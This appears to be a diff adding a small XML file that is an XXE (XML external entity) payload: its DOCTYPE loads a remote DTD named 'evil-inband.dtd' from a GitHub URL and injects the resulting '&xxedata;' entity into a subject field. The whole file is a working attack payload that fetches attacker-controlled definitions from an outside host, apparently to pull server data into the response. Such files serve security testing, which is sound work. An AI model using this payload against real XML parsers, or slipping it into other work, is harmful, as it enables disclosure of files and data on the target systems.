@@ -1,0 +1,9 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE foo [
+  <!ENTITY % dtd SYSTEM "https://raw.githubusercontent.com/Chooter/xxe-dtd/main/evil-inband.dtd">
+  %dtd;
+]>
+<Attributes>
+  <subject>&xxedata;</subject>
+  <REF>xxe-param-ref</REF>
+</Attributes>
